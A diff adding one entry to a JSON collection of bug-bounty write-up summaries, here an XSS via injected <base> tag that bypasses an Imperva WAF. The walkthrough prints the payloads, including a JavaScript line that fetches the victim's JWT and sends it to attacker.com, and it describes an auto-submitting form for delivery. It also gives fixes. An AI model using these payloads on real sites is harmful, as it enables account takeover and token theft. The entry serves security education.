@@ -1,5 +1,45 @@
 [
   {
+    "id": "b2b718161544",
+    "title": "XSS via <base> Tag Injection — Bypassing Imperva WAF",
+    "url": "https://medium.com/@sojitrahiren0/xss-via-base-tag-injection-bypassing-imperva-waf-b348a5226787",
+    "source": {
+      "slug": "medium-tag-bug-bounty",
+      "name": "Medium — #bug-bounty"
+    },
+    "authors": [
+      "VOID"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-11-29T08:17:55.000Z",
+    "added_at": "2026-11-29T10:14:47.714Z",
+    "categories": [
+      "xss"
+    ],
+    "severity": "high",
+    "difficulty": "intermediate",
+    "summary_en": "An attacker bypassed an Imperva WAF by injecting a <base> tag into a vulnerable address field, redirecting relative script loads to an attacker-controlled server to steal user JWTs.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": "The vulnerability was caused by a failure to perform output encoding (converting special characters like < into safe text like &lt;) on the 'Address' parameter at the /path/jsp/ajax/file.jsp endpoint. While the Imperva WAF (a security filter that blocks malicious requests) stopped common script tags, it did not recognize the <base> tag as a threat. This allowed the attacker to manipulate how the browser resolves relative URLs (partial web addresses like /script.js that rely on the current site's domain). Because the application loaded its own JavaScript using these relative paths, the injected tag forced the browser to fetch the scripts from the attacker's server instead of the legitimate one.",
+      "walkthrough": "RECON\n1. The researcher identified a specific web page used for checking service availability.\nEndpoint: https://www.redacted.com/path/jsp/ajax/file.jsp\nWhy: This page accepts user input via a POST request (a method for sending data to a server) and displays it back to the user.\n\n2. They discovered that the 'Address' parameter (a piece of data sent in the request) was reflected directly in the page source without any security cleaning.\nWhy: This is the first sign of a potential injection vulnerability.\n\nDISCOVERY\n3. The researcher tried a standard XSS (Cross-Site Scripting) payload to trigger an alert box.\nPayload: <script>alert(1)</script>\nWhy: This is a basic test to see if the browser will execute injected code (XSS is a bug where an attacker runs code in another user's browser).\n\n4. The Imperva WAF (Web Application Firewall) blocked the request.\nWhy: WAFs use signatures (patterns of known attacks) to stop common tags like <script>.\n\n5. The researcher tested the <base> tag, which defines the default URL for all relative links on a page.\nPayload: <base href=\"https://attacker.com/\">\nWhy: The WAF ignored this tag because it is rarely used for attacks and doesn't contain immediate executable code.\n\nEXPLOITATION\n6. The researcher noted the page loaded its own logic using a relative path (a URL that doesn't include the domain name).\nCode: <script src=\"/static/js/module.js\">\nWhy: Normally, the browser loads this from the real site. With the injected <base> tag, the browser now looks at https://attacker.com/static/js/module.js instead.\n\n7. The researcher set up a server at attacker.com and created a malicious file at the exact path expected.\nPath: /static/js/module.js\nWhy: To ensure the browser finds the 'fake' script when it follows the redirected path.\n\n8. They wrote a JavaScript payload to steal the victim's JWT (a digital ID card used for staying logged in).\nPayload: \nfetch(location.origin + '/auth/v1/login', { credentials: 'include' }).then(r => r.text()).then(t => { new Image().src = 'https://attacker.com/collect?t=' + encodeURIComponent(t); });\nWhy: This code asks the real site for the user's token and sends it to the attacker's server.\n\n9. Because the target endpoint required a POST request, the researcher built a hidden form on their own website.\nWhy: A victim cannot be forced to send a POST request just by clicking a link, so a 'bridge' page is needed to submit the data automatically.\n\nIMPACT\n10. A victim visits the attacker's malicious website.\n11. The hidden form automatically submits the <base> payload to redacted.com.\n12. The victim's browser loads the redacted.com page, sees the <base> tag, and fetches the attacker's script.\n13. The script runs, steals the victim's login token, and the attacker gains full account access.",
+      "example": "Imagine a site 'travel.example.com' that has a search page. When you search for a city, it shows 'Results for: [Your Search]' at the top. If you search for '<base href=\"//evil-site.net\">', the page source becomes: <base href=\"//evil-site.net\"> ... <script src=\"/assets/menu.js\"></script>. The browser, seeing the base tag, will ignore travel.example.com and try to download the menu script from 'https://evil-site.net/assets/menu.js'. If an attacker puts a password-stealing script at that location, they can capture the credentials of any user who views that search result page. This works because the browser trusts the 'base' instruction to redefine where all relative files (images, scripts, CSS) come from.",
+      "takeaway": "When standard XSS payloads are blocked by a WAF, look for 'benign' tags that influence page behavior, like <base>, <form>, or <meta>. The <base> tag is particularly powerful because it can hijack every relative resource load on the page (scripts, styles, and links). Always check if the target application uses relative paths (e.g., src='/js/...') for its scripts. A common mistake for beginners is giving up when <script> is blocked; instead, map out which HTML tags the WAF allows and see if any of them can be used to 'dangle' or redirect content.",
+      "fix": "The primary fix is to implement strict output encoding on all user-supplied data before it is rendered in HTML. For example, the character '<' should be converted to '&lt;'. Additionally, the application should use a Content Security Policy (CSP) header to restrict which domains are allowed to serve scripts. A policy like 'Content-Security-Policy: script-src 'self';' would prevent the browser from loading scripts from an attacker's domain even if a <base> tag is successfully injected. Finally, using absolute URLs (e.g., src='https://redacted.com/js/...') for critical resources reduces the impact of base-tag manipulation.",
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": "While testing the target application at `https://www.redacted.com`, I came across an endpoint used for checking service availability at a given address — `/path/jsp/ajax/file.jsp`. It accepts a POST request with fields like phone number, address, state, prefecture, and so on. What caught my attention was that the address field (`Address`) was being reflected directly into the HTML response without any kind of output encoding. So whatever you put in that field shows up raw in the page source. Now, naturally the first thing I tried was the usual XSS payloads — `<script>alert(1)</script>`, `<img",
+    "ai_generated": true,
+    "engagement": null,
+    "score": 53
+  },
+  {
     "id": "e6782d839f82",
     "title": "Stored XSS via deletion popup message that leads to privilege escalation",
     "url": "https://medium.com/@abdalla_M/stored-xss-via-deletion-popup-message-that-leads-to-privilege-escalation-cae98437dadd",
